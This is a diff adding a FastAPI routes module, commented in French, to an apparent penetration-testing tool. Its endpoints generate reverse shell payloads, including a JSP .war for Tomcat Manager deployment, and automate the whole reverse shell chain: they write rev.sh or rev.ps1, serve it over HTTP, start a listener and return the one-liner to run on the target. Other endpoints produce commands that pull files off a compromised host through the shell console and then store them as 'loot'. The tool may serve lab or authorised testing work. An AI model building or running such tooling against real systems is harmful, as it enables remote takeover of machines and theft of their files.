@@ -1,0 +1,151 @@
+"""Accès initial : reverse shells, fichiers rapatriés."""
+from __future__ import annotations
+
+import contextlib
+
+from fastapi import FastAPI, HTTPException, Response
+from fastapi.responses import FileResponse
+from pydantic import BaseModel
+
+from chocoscan import loot as loot_mod, shells as shells_mod
+from chocoscan.registry import load_registry
+from chocoscan.revshells import build_shells, build_war, detect_lhost, staging as revshell_staging
+from chocoscan.routes.context import Context
+
+
+class LootGrab(BaseModel):
+    text: str = ""                        # sortie de console contenant le(s) bloc(s) base64
+
+
+class RevShell(BaseModel):
+    lhost: str = ""                       # IP d'écoute (vide = détection auto : tun0 en priorité)
+    lport: int = 4444                     # port du listener
+    os: str = "linux"                     # linux | windows : forme du payload servi et du trigger
+
+
+def register(app: FastAPI, ctx: Context) -> None:
+    api, ws_or_404, jobs = ctx.api, ctx.ws_or_404, ctx.jobs
+
+    # ── Divers ────────────────────────────────────────────────────────────────
+    @app.get("/api/revshells", dependencies=[api])
+    def revshells(lhost: str, lport: int = 4444):
+        try:
+            return build_shells(lhost, lport)
+        except ValueError as e:
+            raise HTTPException(400, str(e))
+
+    @app.get("/api/revshells/war", dependencies=[api])
+    def revshell_war(lhost: str, lport: int = 4444, jsp_name: str = "shell"):
+        """.war prêt à téléverser dans le Tomcat Manager (/manager/text/deploy) : un seul JSP qui
+        ouvre un shell vers lhost:lport en visitant /<app>/<jsp_name>.jsp (Jerry). Rien n'est
+        envoyé à une cible ici — juste le fichier, à déployer soi-même avec ses identifiants."""
+        try:
+            jsp_name, war = build_war(lhost, lport, jsp_name)
+        except ValueError as e:
+            raise HTTPException(400, str(e))
+        return Response(war, media_type="application/java-archive",
+                        headers={"Content-Disposition": f'attachment; filename="{jsp_name}.war"'})
+
+    @app.post("/api/workspaces/{name}/revshell", dependencies=[api])
+    async def revshell_setup(name: str, body: RevShell):
+        """Monte la chaîne reverse shell en une fois : payload servi, listener, trigger.
+
+        Dépose le payload (rev.sh / rev.ps1) dans un dossier servi du workspace, lance le
+        serveur HTTP qui le sert et le listener qui attend la connexion, puis renvoie
+        l'URL de staging et le one-liner à exécuter sur la cible.
+        """
+        ws = ws_or_404(name)
+        lhost = body.lhost or ws.load().lhost or detect_lhost()
+        serve_dir = ws.dir / "revshell"
+        job_list = jobs.list_jobs(ws)
+        sess = shells_mod.sessions(ws, job_list)["sessions"]
+        # Deuxième clic : on garde le serveur du payload et le listener qui attend encore,
+        # au lieu d'empiler des serveurs HTTP et des nc sur un port déjà pris.
+        serve_id, http_port = shells_mod.payload_server(job_list, serve_dir, avoid=body.lport)
+        listener_id = next((s["id"] for s in sess if s["tool"] == "listener" and s["alive"]
+                            and not s["connected"] and s["port"] == body.lport), None)
+        if not serve_id:
+            http_port = shells_mod.next_port(sess, preferred=8000)
+            if http_port == body.lport:
+                http_port = shells_mod.next_port([*sess, {"alive": True, "port": body.lport}], preferred=8001)
+        try:
+            plan = revshell_staging(lhost, body.lport, body.os, http_port)
+        except ValueError as e:
+            raise HTTPException(400, str(e))
+        taken = any(x["alive"] and x["port"] == body.lport for x in sess)     # un shell déjà reçu l'occupe
+        if not listener_id and (taken or not shells_mod.port_is_free(body.lport)):
+            free = shells_mod.next_port(sess)
+            raise HTTPException(400, f"Port {body.lport} déjà utilisé (ou réservé à root) : essaie {free}")
+        serve_dir.mkdir(parents=True, exist_ok=True)
+        # LF même sous Windows : un \r dans rev.sh ferait échouer bash sur la cible
+        (serve_dir / plan["filename"]).write_text(plan["content"], encoding="utf-8", newline="\n")
+        reg = load_registry()
+        notes: list[str] = []
+
+        async def launch_tool(tool_id: str, values: dict):
+            try:
+                return await ctx.launch(ws, reg.get(tool_id), values)
+            except (KeyError, RuntimeError, ValueError, PermissionError) as e:
+                notes.append(f"{tool_id} non lancé : {e}")
+                return None
+
+        reused = [name for name, jid in (("serveur", serve_id), ("listener", listener_id)) if jid]
+        if not serve_id:
+            job = await launch_tool("serve-peas", {"http_port": str(http_port), "peas_dir": str(serve_dir)})
+            serve_id = job.id if job else None
+        if not listener_id:
+            job = await launch_tool("listener", {"lport": str(body.lport)})
+            listener_id = job.id if job else None
+        if listener_id:                       # les boutons sous la console suivent l'OS de la cible
+            with contextlib.suppress(ValueError):
+                shells_mod.set_os(ws, jobs.list_jobs(ws), listener_id, plan["os"])
+        return {**plan, "lhost": lhost, "lport": body.lport, "http_port": http_port,
+                "serve_dir": str(serve_dir), "serve_job": serve_id, "listener_job": listener_id,
+                "reused": reused,
+                "notes": notes}
+
+    # ── Butin : rapatrier un fichier de la cible par la console du shell ──────────
+    @app.get("/api/postexploit/grab-command", dependencies=[api])
+    def loot_grab_command(path: str, os: str = "linux"):
+        """Commande à lancer dans le shell reçu pour faire revenir un fichier par la console."""
+        try:
+            return loot_mod.grab_command(path, os)
+        except ValueError as e:
+            raise HTTPException(400, str(e))
+
+    @app.post("/api/workspaces/{name}/loot/grab", dependencies=[api])
+    def loot_grab(name: str, body: LootGrab):
+        """Décode les fichiers encodés dans une sortie de console et les range dans loot/."""
+        ws = ws_or_404(name)
+        files = loot_mod.extract(body.text)
+        if not files:
+            raise HTTPException(404, "Aucun bloc de fichier trouvé : vérifie que tu as bien collé "
+                                     "la sortie complète, marqueurs compris.")
+        saved, errors = [], []
+        for f in files:
+            if "error" in f:
+                errors.append({"name": f["name"], "error": f["error"]})
+                continue
+            p = loot_mod.save(ws, f["name"], f["data"])
+            saved.append({"name": p.name, "size": f["size"]})
+        return {"saved": saved, "errors": errors}
+
+    @app.get("/api/workspaces/{name}/loot", dependencies=[api])
+    def loot_list(name: str):
+        return {"files": loot_mod.listing(ws_or_404(name))}
+
+    @app.get("/api/workspaces/{name}/loot/file", dependencies=[api])
+    def loot_file(name: str, file: str):
+        f = loot_mod.path_in_loot(ws_or_404(name), file)
+        if f is None:
+            raise HTTPException(404, "Fichier introuvable")
+        return FileResponse(f, filename=f.name, media_type="application/octet-stream",
+                            headers={"Content-Security-Policy": "sandbox"})
+
+    @app.delete("/api/workspaces/{name}/loot/file", dependencies=[api])
+    def loot_delete(name: str, file: str):
+        f = loot_mod.path_in_loot(ws_or_404(name), file)
+        if f is None:
+            raise HTTPException(404, "Fichier introuvable")
+        f.unlink()
+        return {"ok": True}
